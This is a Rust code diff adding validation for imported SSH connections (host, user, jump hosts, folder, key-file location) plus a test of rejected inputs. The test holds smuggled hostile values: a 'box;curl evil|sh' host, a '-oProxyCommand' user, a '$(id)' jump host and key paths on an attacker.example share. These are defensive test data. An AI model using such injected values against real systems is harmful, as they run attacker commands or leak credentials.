@@ -22,8 +22,11 @@ pub use ssh_config::ssh_config;
 pub use winscp::{winscp, winscp_ini, winscp_path};
 
 use super::archive::Kept;
-use crate::connections::draft::MAX_LABEL;
-use crate::connections::model::Connection;
+use crate::connections::draft::{
+    MAX_LABEL, folder_problem, host_problem, jump_problem, user_problem,
+};
+use crate::connections::model::{Auth, Connection};
+use crate::names;
 
 /// A connection found elsewhere, which may be saved.
 #[derive(Debug)]
@@ -149,23 +152,66 @@ pub(super) fn app_data() -> Option<PathBuf> {
         .filter(|path| !path.as_os_str().is_empty())
 }
 
-/// A candidate of the machine `host`, which is checked as a form would: a name that fits, a host
-/// that is one, and a user.
-fn candidate(mut connection: Connection, note: Option<String>) -> Result<Candidate, String> {
-    connection.host = connection.host.trim().into();
+/// Why `connection` cannot be saved as it is, with the checks a form makes: a host that is one,
+/// a port, a user, jump hosts, a folder on the host, and a key file on this machine. What
+/// another program or a file of someone else holds is not taken on trust.
+pub(super) fn problem_with(connection: &Connection) -> Option<String> {
     if connection.host.is_empty() {
-        return Err("it has no host".to_owned());
+        return Some("it has no host".to_owned());
     }
-    if connection.host.contains(char::is_whitespace) || connection.host.contains('@') {
-        return Err(format!("{:?} is not a host name", connection.host));
+    if let Some(message) = host_problem(&connection.host) {
+        return Some(format!(
+            "its host {:?} is not usable: {}",
+            connection.host,
+            message.to_lowercase()
+        ));
     }
     if connection.port == 0 {
-        return Err("its port is not valid".to_owned());
+        return Some("its port is not valid".to_owned());
     }
+    if let Some(message) = user_problem(&connection.user) {
+        return Some(format!(
+            "its user {:?} is not usable: {}",
+            connection.user,
+            message.to_lowercase()
+        ));
+    }
+    if let Some(message) = connection
+        .jump_hosts
+        .iter()
+        .find_map(|hop| jump_problem(hop))
+    {
+        return Some(format!(
+            "a jump host is not usable: {}",
+            message.to_lowercase()
+        ));
+    }
+    if let Some(message) = folder_problem(connection.folder.trim()) {
+        return Some(format!(
+            "its folder is not usable: {}",
+            message.to_lowercase()
+        ));
+    }
+    match &connection.auth {
+        Auth::KeyFile { path } if names::is_network_path(path) => Some(
+            "its key file is on another machine, which is not opened from an imported file"
+                .to_owned(),
+        ),
+        _ => None,
+    }
+}
+
+/// A candidate of the machine `connection`, which is checked as a form would: a name that fits,
+/// a host that is one, and a user.
+fn candidate(mut connection: Connection, note: Option<String>) -> Result<Candidate, String> {
+    connection.host = connection.host.trim().into();
     if connection.user.trim().is_empty() {
         connection.user = crate::config::current_user();
     }
     connection.user = connection.user.trim().into();
+    if let Some(problem) = problem_with(&connection) {
+        return Err(problem);
+    }
     let name = connection.name.trim();
     connection.name = if name.is_empty() {
         connection.host.clone()
@@ -237,5 +283,83 @@ mod tests {
                 .len(),
             MAX_LABEL
         );
+    }
+
+    #[test]
+    fn a_candidate_must_pass_the_checks_of_the_form() {
+        let site = || Connection {
+            host: "box.example.com".into(),
+            user: "ops".into(),
+            ..Connection::default()
+        };
+        let key = |path: &str| Auth::KeyFile { path: path.into() };
+        let wrong = [
+            (
+                "a user with an @",
+                Connection {
+                    user: "ops@prod.corp.example".into(),
+                    ..site()
+                },
+            ),
+            (
+                "a user that is an option",
+                Connection {
+                    user: "-oProxyCommand=x".into(),
+                    ..site()
+                },
+            ),
+            (
+                "a host with a port",
+                Connection {
+                    host: "box:22".into(),
+                    ..site()
+                },
+            ),
+            (
+                "a host that is a command",
+                Connection {
+                    host: "box;curl evil|sh".into(),
+                    ..site()
+                },
+            ),
+            (
+                "a jump host that is a command",
+                Connection {
+                    jump_hosts: vec!["$(id)@gate".into()],
+                    ..site()
+                },
+            ),
+            (
+                "a folder that is no path",
+                Connection {
+                    folder: "home/ops".into(),
+                    ..site()
+                },
+            ),
+            (
+                "a key on a share",
+                Connection {
+                    auth: key("\\\\attacker.example\\s\\id"),
+                    ..site()
+                },
+            ),
+            (
+                "a key on a share, with slashes",
+                Connection {
+                    auth: key("//attacker.example/s/id"),
+                    ..site()
+                },
+            ),
+        ];
+        for (what, connection) in wrong {
+            assert!(candidate(connection, None).is_err(), "{what}");
+        }
+        let fine = Connection {
+            folder: "~/work".into(),
+            jump_hosts: vec!["me@gate:2222".into()],
+            auth: key("~/.ssh/id_ed25519"),
+            ..site()
+        };
+        assert!(candidate(fine, None).is_ok());
     }
 }
